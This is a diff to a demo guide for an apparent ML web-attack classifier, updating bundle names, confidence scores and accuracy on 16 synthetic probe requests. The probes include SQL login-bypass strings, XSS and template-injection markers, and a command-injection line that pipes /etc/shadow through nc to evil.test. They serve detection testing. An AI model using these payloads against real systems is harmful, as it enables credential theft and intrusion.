@@ -2,7 +2,7 @@
 
 Requests to paste into **Testing Lab** and a CSV for **Bulk Analysis**. Every request is synthetic and uses a reserved `.test` host. `test.csv` holds the same 16 requests, so the two modes can be compared row by row.
 
-The hand-written probes in `ML/probes/manual_probes_v1.json` are the source. Results below come from a real run of the three models in installation `ML/runs/m8-v5/install` (bundle `prism-wamm-v2`), through manual analysis and bulk analysis with identical outcomes. The probes are not held-out data, so they show the pipeline and the placements work, not general accuracy.
+The hand-written probes in `ML/probes/manual_probes_v1.json` are the source. Results below come from a real run of the three models in installation `ML/runs/m8-v7/install` (bundle `prism-wamm-v4`, feature schema 3 with calibrated scores), through manual analysis and bulk analysis with identical outcomes. The probes are not held-out data, so they show the pipeline and the placements work, not general accuracy.
 
 ## Start the demo
 
@@ -38,7 +38,7 @@ Accept-Encoding: gzip, deflate
 
 | Model | Observed |
 | --- | --- |
-| LR | normal@0.82 |
+| LR | normal@0.95 |
 | DT | normal@1.00 |
 | ANN | normal@1.00 |
 
@@ -62,9 +62,9 @@ username=mariam.hassan&password=Tr0ub4dor%263
 
 | Model | Observed |
 | --- | --- |
-| LR | normal@0.64 |
+| LR | normal@0.94 |
 | DT | normal@1.00 |
-| ANN | normal@1.00 |
+| ANN | normal@0.99 |
 
 #### A3. JSON address update
 
@@ -86,9 +86,9 @@ Content-Length: 101
 
 | Model | Observed |
 | --- | --- |
-| LR | sql_injection@0.26 (wrong) |
-| DT | normal@1.00 |
-| ANN | normal@1.00 |
+| LR | normal@0.94 |
+| DT | normal@0.89 |
+| ANN | normal@0.95 |
 
 #### A4. Login bypass in the body
 
@@ -110,9 +110,9 @@ username=admin'--&password=' OR '1'='1' --
 
 | Model | Observed |
 | --- | --- |
-| LR | sql_injection@0.93 |
-| DT | sql_injection@0.58 |
-| ANN | sql_injection@0.95 |
+| LR | sql_injection@0.87 |
+| DT | sql_injection@1.00 |
+| ANN | sql_injection@1.00 |
 
 #### A5. UNION SELECT in the query string
 
@@ -130,7 +130,7 @@ Accept-Encoding: gzip, deflate
 
 | Model | Observed |
 | --- | --- |
-| LR | sql_injection@0.88 |
+| LR | sql_injection@0.99 |
 | DT | sql_injection@1.00 |
 | ANN | sql_injection@1.00 |
 
@@ -150,7 +150,7 @@ Accept-Encoding: gzip, deflate
 
 | Model | Observed |
 | --- | --- |
-| LR | cross_site_scripting@1.00 |
+| LR | cross_site_scripting@0.72 |
 | DT | cross_site_scripting@1.00 |
 | ANN | cross_site_scripting@1.00 |
 
@@ -170,7 +170,7 @@ Accept-Encoding: gzip, deflate
 
 | Model | Observed |
 | --- | --- |
-| LR | path_traversal@0.83 |
+| LR | path_traversal@0.91 |
 | DT | path_traversal@1.00 |
 | ANN | path_traversal@1.00 |
 
@@ -194,7 +194,7 @@ host=127.0.0.1;cat /etc/shadow | nc evil.test 4444
 
 | Model | Observed |
 | --- | --- |
-| LR | os_command_injection@0.70 |
+| LR | os_command_injection@0.68 |
 | DT | os_command_injection@1.00 |
 | ANN | os_command_injection@1.00 |
 
@@ -217,7 +217,7 @@ Cache-Control: max-age=0
 
 | Model | Observed |
 | --- | --- |
-| LR | normal@0.51 |
+| LR | normal@0.98 |
 | DT | normal@1.00 |
 | ANN | normal@1.00 |
 
@@ -242,7 +242,7 @@ Cookie: wordpress_test_cookie=WP%20Cookie%20check; wp-settings-time-1=1620000000
 
 | Model | Observed |
 | --- | --- |
-| LR | sql_injection@0.26 (wrong) |
+| LR | normal@0.98 |
 | DT | normal@1.00 |
 | ANN | normal@1.00 |
 
@@ -266,7 +266,7 @@ Cookie: wordpress_test_cookie=WP%20Cookie%20check; wp-settings-time-1=1620000000
 
 | Model | Observed |
 | --- | --- |
-| LR | sql_injection@0.96 |
+| LR | sql_injection@1.00 |
 | DT | sql_injection@1.00 |
 | ANN | sql_injection@1.00 |
 
@@ -290,7 +290,7 @@ Cookie: wordpress_test_cookie=WP%20Cookie%20check; wp-settings-time-1=1620000000
 
 | Model | Observed |
 | --- | --- |
-| LR | sql_injection@0.97 |
+| LR | sql_injection@1.00 |
 | DT | sql_injection@1.00 |
 | ANN | sql_injection@1.00 |
 
@@ -314,7 +314,7 @@ Cookie: wordpress_test_cookie=WP%20Cookie%20check; wp-settings-time-1=1620000000
 
 | Model | Observed |
 | --- | --- |
-| LR | path_traversal@0.89 |
+| LR | path_traversal@0.96 |
 | DT | path_traversal@1.00 |
 | ANN | path_traversal@1.00 |
 
@@ -338,7 +338,7 @@ Cookie: session=8c3f2a91d4e74b0e; display_name=%22%3E%3Cscript%3Ealert%28documen
 
 | Model | Observed |
 | --- | --- |
-| LR | cross_site_scripting@1.00 |
+| LR | cross_site_scripting@0.95 |
 | DT | cross_site_scripting@1.00 |
 | ANN | cross_site_scripting@1.00 |
 
@@ -362,8 +362,8 @@ Cookie: session=8c3f2a91d4e74b0e; uid=1%7cping%20-n%2021%20127.0.0.1%7c
 
 | Model | Observed |
 | --- | --- |
-| LR | os_command_injection@0.43 |
-| DT | os_command_injection@1.00 |
+| LR | os_command_injection@0.42 |
+| DT | os_command_injection@0.99 |
 | ANN | os_command_injection@1.00 |
 
 #### BA6. Template expression markers in a cookie
@@ -386,7 +386,7 @@ Cookie: session=8c3f2a91d4e74b0e; lang=en%7B%7B7*7%7D%7D; greeting=%24%7B7*7%7D
 
 | Model | Observed |
 | --- | --- |
-| LR | server_side_template_injection@0.19 |
+| LR | server_side_template_injection@0.85 |
 | DT | server_side_template_injection@1.00 |
 | ANN | server_side_template_injection@1.00 |
 
@@ -402,15 +402,15 @@ Expected bulk results are the same as the manual table above, request by request
 
 | Model | Malicious / normal verdicts | Accuracy on the 16 labels |
 | --- | --- | --- |
-| LR | 13 malicious, 3 normal | 14 of 16 (A3 and BN2 are called `sql_injection`) |
+| LR | 11 malicious, 5 normal | 16 of 16 |
 | DT | 11 malicious, 5 normal | 16 of 16 |
 | ANN | 11 malicious, 5 normal | 16 of 16 |
 
-LR is the weakest model and flags two normal requests at low confidence. A bulk row that differs from its manual result for the same model is a bug.
+LR is still the weakest model overall (held-out macro F1 0.467), and these 16 requests are not held-out data, so a clean sweep here is not a general accuracy claim. A bulk row that differs from its manual result for the same model is a bug.
 
 ## Extra checks
 
 - **Line endings:** paste any request once as is, then again with Windows line endings. The verdict must not change.
 - **History:** every analysis appears in Live Traffic & History and opens a detail page. Malicious rows link to an alert.
 - **Bad input:** a CSV with a blank request cell must reject that record with `blank_request` and still run the rest.
-- **Benchmark:** the Model Benchmark page should show bundle `prism-wamm-v2` and its held-out results (macro F1: LR 0.455, DT 0.750, ANN 0.748).
+- **Benchmark:** the Model Benchmark page should show bundle `prism-wamm-v4` and its held-out results (macro F1: LR 0.467, DT 0.764, ANN 0.743).
